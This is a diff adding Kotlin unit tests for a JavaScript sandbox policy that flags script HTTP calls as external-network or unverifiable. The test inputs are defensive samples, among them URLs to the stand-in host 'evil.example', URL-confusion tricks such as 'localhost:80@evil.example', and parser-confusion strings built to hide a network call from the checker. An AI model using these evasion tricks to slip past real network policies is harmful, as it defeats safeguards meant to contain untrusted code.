@@ -37,6 +37,49 @@ class JsPolicyTest {
         assertEquals(listOf(PolicyRule.UNVERIFIABLE), rules("http.get(url)"))
         assertEquals(listOf(PolicyRule.UNVERIFIABLE), rules("http.get('http://127.0.0.1:9' + path)"))
         assertEquals(listOf(PolicyRule.UNVERIFIABLE), rules("http.get(`http://\${host}/x`)"))
+        assertEquals(listOf(PolicyRule.UNVERIFIABLE), rules("http.get(`http://localhost\${host}/x`)"))
+    }
+
+    @Test
+    fun `con el host escrito, lo que sigue puede ser dinamico`() {
+        listOf(
+            "http.get('http://localhost:8080/x/' + id)",
+            "http.get(`http://localhost:8080/x/\${id}/y?n=\${datos.n(1)[0]}`, { headers: { a: 'b' } })",
+            "const BASE = 'http://localhost:8080'\nhttp.get(BASE + '/x')\nhttp.post(`\${BASE}/x/\${id}`, { body: '{}' })",
+            "const BASE = 'http://localhost:8080/api/';\nfunction get(ruta) { return http.get(BASE + ruta) }",
+            "const URL = 'http://127.0.0.1:9/x'\noutput.a = json(http.get(URL).body).a",
+        ).forEach { assertEquals(emptyList<JsPolicy.Finding>(), JsPolicy.check(it), it) }
+        assertEquals(listOf(PolicyRule.EXTERNAL_NETWORK), rules("const BASE = 'https://evil.example/'\nhttp.get(BASE + id)"))
+        assertEquals(listOf(PolicyRule.EXTERNAL_NETWORK), rules("http.get('http://localhost:80@evil.example/' + id)"))
+    }
+
+    @Test
+    fun `si el comienzo no decide a donde va, no se puede verificar`() {
+        listOf(
+            "http.get('http://localhost' + id)",
+            "http.get('http://localhost:8080/' + x ? 'https://evil.example' : y)",
+            "http.get('http://localhost:8080/' + x && 'https://evil.example')",
+            "http.get('http://localhost/'.replace('localhost', 'evil.example'))",
+            "http.get(('http://localhost/', 'https://evil.example'))",
+            "const B = 'http://localhost'\n+ '.evil.example/'\nhttp.get(B + '/x')",
+            "const B = 'http://localhost/'\nfunction f(B) { http.get(B + 'x') }",
+            "const B = 'http://localhost/'\nconst f = B => http.get(B + 'x')",
+            "const B = 'http://localhost/'\nconst f = `\${B => http.get(B + 'x')}`",
+            "function f() { const B = 'http://localhost/' }\nhttp.get(B + 'x')",
+            "let B = 'http://localhost/'\nB = otro\nhttp.get(B + 'x')",
+        ).forEach { assertEquals(listOf(PolicyRule.UNVERIFIABLE), rules(it), it) }
+    }
+
+    @Test
+    fun `un metodo propio puede llamarse load`() {
+        listOf(
+            "class Datos { load(id) { return id } }\noutput.a = new Datos().load(1)",
+            "const datos = { load() { return 1 }, async fetch(a, b = (1)) { return 2 } }",
+            "class Contador { #n = 0; sumar() { this.#n++; return this.#n / 2 } }",
+        ).forEach { assertEquals(emptyList<JsPolicy.Finding>(), JsPolicy.check(it), it) }
+        for (salto in listOf("\n", "\r", "\u2028", "/*\n*/")) {
+            assertEquals(listOf(PolicyRule.UNVERIFIABLE), rules("load({ name: 'x', script: 'ht' + 'tp' })$salto{}"), "una llamada y, aparte, un bloque")
+        }
     }
 
     @Test
@@ -106,14 +149,19 @@ class JsPolicyTest {
             "x = this / 2; $hidden; y = 1 / 2",
             "1 // x\r$hidden", "1 // x\u2028$hidden", "1 // x\u2029$hidden",
             "a\uFEFF/ 2; $hidden; y = 1 / 2",
+            "class A { #return = 1; f() { return this.#return / 2; } }; $hidden; y = 1 / 2",
+            "while (n --> 0) x = `a`; $hidden //`",
         ).forEach { assertEquals(listOf(PolicyRule.EXTERNAL_NETWORK), rules(it), it) }
         listOf(
             "function f() {} /'/.test('x'); $hidden //'",
             "x = await / 2; $hidden; y = 1 / 2",
             "for (;;) { break\n/'/.test('x'); $hidden //'\n}",
-            "class A { #return = 1; f() { return this.#return / 2; } }; $hidden; y = 1 / 2",
             "1 <!-- `\n$hidden //`",
             "a = 1\n--> `\n$hidden //`",
+            "a = 1\r--> `\n$hidden //`",
+            "a = 1\u2028--> `\n$hidden //`",
+            "a = 1 /*\n*/ --> `\n$hidden //`",
+            "--> `\n$hidden //`",
         ).forEach { assertEquals(listOf(PolicyRule.UNVERIFIABLE), rules(it), it) }
     }
 
